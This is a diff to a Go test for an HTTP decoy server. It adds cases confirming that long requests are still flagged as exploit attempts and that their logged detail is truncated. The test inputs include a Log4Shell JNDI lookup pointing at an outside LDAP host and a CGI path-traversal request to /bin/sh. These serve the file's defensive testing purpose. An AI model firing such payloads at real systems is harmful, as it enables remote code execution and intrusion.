@@ -283,6 +283,15 @@ func TestHTTPDecoy(t *testing.T) {
 		return "", event.Event{}
 	}
 
+	// The attack can be far into a long request, or the request too long.
+	for _, long := range []string{
+		"GET /?pad=" + strings.Repeat("A", 3000) + "&x=${jndi:ldap://198.51.100.1/a} HTTP/1.1\r\nHost: x\r\n\r\n",
+		"GET /cgi-bin/../../../../bin/sh?pad=" + strings.Repeat("A", 9000) + " HTTP/1.1\r\nHost: x\r\n\r\n",
+	} {
+		if _, ev := send(long); ev.Kind != event.KindExploit || !strings.HasPrefix(ev.Detail, "GET /") || len(ev.Detail) > 310 {
+			t.Errorf("long request: event = %+v", ev)
+		}
+	}
 	reply, ev := send("GET /?x=${jndi:ldap://198.51.100.1/a} HTTP/1.1\r\nHost: x\r\nUser-Agent: Mozilla/5.0\r\n\r\n")
 	if !strings.HasPrefix(reply, "HTTP/1.1 404 Not Found\r\n") || !strings.Contains(reply, "Server: nginx") {
 		t.Fatalf("reply = %q", reply)
